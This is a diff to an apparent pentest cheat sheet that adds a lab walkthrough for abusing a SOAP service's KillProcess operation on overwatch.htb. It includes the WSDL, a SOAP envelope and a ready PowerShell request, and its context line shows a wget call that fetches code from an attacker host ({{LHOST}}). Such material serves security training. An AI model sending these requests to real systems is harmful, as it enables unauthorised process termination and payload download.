@@ -131,9 +131,92 @@ os.system("wget http://{{LHOST}}/test-python")
         ]
     },
     {
-        chapter: "8. Misconfiguration & Information Disclosure",
+        chapter: "8. Miscellaneous",
         chapter_commands: [
-            // Default creds, exposed admin panels, verbose errors, directory listing, .git exposure
+            {
+                title: "prepare SOAP request",
+                explanation: "try to build a SOAP request and send it to the server, to check if the server is vulnerable to SOAP-based attacks",
+                language: bash,
+                command: "Prepare SOAP request",
+                command_variation: `# SOAP Service Exploitation via WSDL
+
+# 1. Read the WSDL Schema
+# Key things to extract:
+- Target namespace: -> "http://tempuri.org/"
+- Endpoint URL: -> "http://overwatch.htb:8000/MonitorService"
+- Operations: -> "StartMonitoring, StopMonitoring, KillProcess"
+- Parameters: -> "KillProcess takes 'processName' (xs:string)"
+
+# Example WSDL (trimmed):
+<?xml version="1.0" encoding="utf-8"?>
+<wsdl:definitions name="MonitoringService" targetNamespace="http://tempuri.org/">
+  <wsdl:types>
+    <xs:schema elementFormDefault="qualified" targetNamespace="http://tempuri.org/">
+
+      # No parameters
+      <xs:element name="StartMonitoring">
+        <xs:complexType><xs:sequence /></xs:complexType>
+      </xs:element>
+
+      # No parameters
+      <xs:element name="StopMonitoring">
+        <xs:complexType><xs:sequence /></xs:complexType>
+      </xs:element>
+
+      # Takes 'processName' (string)
+      <xs:element name="KillProcess">
+        <xs:complexType>
+          <xs:sequence>
+            <xs:element minOccurs="0" name="processName" nillable="true" type="xs:string" />
+          </xs:sequence>
+        </xs:complexType>
+      </xs:element>
+
+      # Response elements omitted for brevity
+    </xs:schema>
+  </wsdl:types>
+  # ... bindings ... 
+  <wsdl:service name="MonitoringService">
+    <wsdl:port name="BasicHttpBinding_IMonitoringService" binding="tns:BasicHttpBinding_IMonitoringService">
+      <soap:address location="http://overwatch.htb:8000/MonitorService" />
+    </wsdl:port>
+  </wsdl:service>
+</wsdl:definitions>
+
+
+# 2. Build the SOAP Request
+# Template structure:
+<?xml version="1.0" encoding="utf-8"?>
+<soap:Envelope
+  xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+  xmlns:tns="http://tempuri.org/">                           # targetNamespace from WSDL
+  <soap:Body>
+    <tns:OperationName>                                            # method name from WSDL
+      <tns:paramName>value</tns:paramName>    # parameters from xs:sequence
+    </tns:OperationName>
+  </soap:Body>
+</soap:Envelope>
+
+# Concrete example -- KillProcess("notepad.exe"):
+<?xml version="1.0" encoding="utf-8"?>
+<soap:Envelope
+  xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+  xmlns:tns="http://tempuri.org/">
+  <soap:Body>
+    <tns:KillProcess>
+      <tns:processName>notepad.exe</tns:processName>
+    </tns:KillProcess>
+  </soap:Body>
+</soap:Envelope>
+
+# 3. Send the request
+SOAPAction header format: "http://tempuri.org/IMonitoringService/<OperationName>"
+                                                       ^-- namespace            ^-- interface         ^-- method
+
+# PowerShell : Invoke-WebRequest
+(Invoke-WebRequest -Uri "http://overwatch.htb:8000/MonitorService" -Method POST -Headers @{"Content-Type"="text/xml";"SOAPAction"='"http://tempuri.org/IMonitoringService/KillProcess"'} -Body '<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:tns="http://tempuri.org/"><soap:Body><tns:KillProcess><tns:processName>notepad.exe</tns:processName></tns:KillProcess></soap:Body></soap:Envelope>' -UseBasicParsing).Content
+`
+            },
         ]
-    }
+    },
 ];
